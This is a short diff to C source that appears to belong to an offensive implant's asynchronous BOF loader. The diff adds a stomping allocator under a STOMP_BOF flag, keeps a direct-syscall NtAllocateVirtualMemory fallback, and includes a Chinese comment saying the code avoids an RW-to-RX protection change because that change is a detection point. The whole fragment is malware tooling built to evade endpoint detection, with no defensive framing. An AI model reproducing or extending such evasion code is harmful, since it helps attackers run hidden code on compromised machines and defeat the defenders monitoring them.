@@ -1,6 +1,7 @@
 #include "Boffer.h"
 #include "bof_loader.h"
 #include "utils.h"
+#include "Stomper.h"
 #include "Syscalls.h"
 
 Boffer* g_AsyncBofManager = NULL;
@@ -125,7 +126,11 @@ DWORD WINAPI AsyncBofThreadProc(LPVOID lpParameter)
     
     SIZE_T szMf = MAP_FUNCTIONS_SIZE;
     ctx->mapFunctions = NULL;
-    NtAllocateVirtualMemory_SYSCALL(NtCurrentProcess(), (PVOID*)&ctx->mapFunctions, 0, &szMf, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+#ifdef STOMP_BOF
+    ctx->mapFunctions = (LPVOID*)StompAlloc(MAP_FUNCTIONS_SIZE);
+#endif
+    if (!ctx->mapFunctions)
+        NtAllocateVirtualMemory_SYSCALL(NtCurrentProcess(), (PVOID*)&ctx->mapFunctions, 0, &szMf, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
     /* mapFunctions 只需可读写：不要做 RW -> RX 的保护属性变更（检测点） */
 
     if (!ctx->mapFunctions) {
